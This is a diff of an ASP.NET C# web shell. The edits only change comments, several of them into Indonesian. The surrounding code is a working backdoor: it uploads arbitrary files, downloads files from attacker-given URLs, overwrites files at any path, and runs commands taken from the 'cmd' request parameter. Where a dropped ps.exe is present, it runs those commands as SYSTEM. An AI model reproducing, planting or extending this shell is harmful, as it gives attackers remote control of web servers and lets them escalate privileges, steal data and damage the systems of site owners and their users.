@@ -17,7 +17,7 @@
         cwd = string.IsNullOrEmpty(reqPath) ? Server.MapPath(".") : reqPath;
         try { cwd = Path.GetFullPath(cwd); if (!Directory.Exists(cwd)) cwd = Server.MapPath("."); } catch { cwd = Server.MapPath("."); }
 
-        // Upload
+        // Upload File Biasa
         if (Request.Files.Count > 0 && Request.Files[0].FileName != "") {
             try {
                 string target = Path.Combine(cwd, Path.GetFileName(Request.Files[0].FileName));
@@ -26,7 +26,7 @@
             } catch (Exception ex) { msg = "<font color='red'>Upload Failed: " + ex.Message + "</font>"; }
         }
 
-        // Wget
+        // Wget (Download dari URL)
         if (!string.IsNullOrEmpty(Request["darilink"]) && !string.IsNullOrEmpty(Request["namalink"])) {
             try {
                 string target = Path.Combine(cwd, Request["namalink"]);
@@ -60,11 +60,12 @@
             try { File.WriteAllText(Request["edit_path"], Request["content"]); msg = "<font color='green'>Saved!</font>"; } catch (Exception ex) { msg = "<font color='red'>Error: " + ex.Message + "</font>"; }
         }
 
-        // Command Execution
+        // Command Execution (via ps.exe / SYSTEM)
         if (!string.IsNullOrEmpty(Request["cmd"])) {
             string tempOut = Path.GetTempFileName();
             try {
                 string psExe = @"C:\Windows\Temp\ps.exe";
+                // Jika ps.exe ada, eksekusi sebagai SYSTEM
                 string cmdline = File.Exists(psExe) ? string.Format("\"{0}\" -c \"cmd /c {1} > {2}\"", psExe, Request["cmd"], tempOut) : string.Format("/c {0} > {1}", Request["cmd"], tempOut);
                 ProcessStartInfo psi = new ProcessStartInfo("cmd.exe", cmdline);
                 psi.UseShellExecute = false; psi.CreateNoWindow = true;
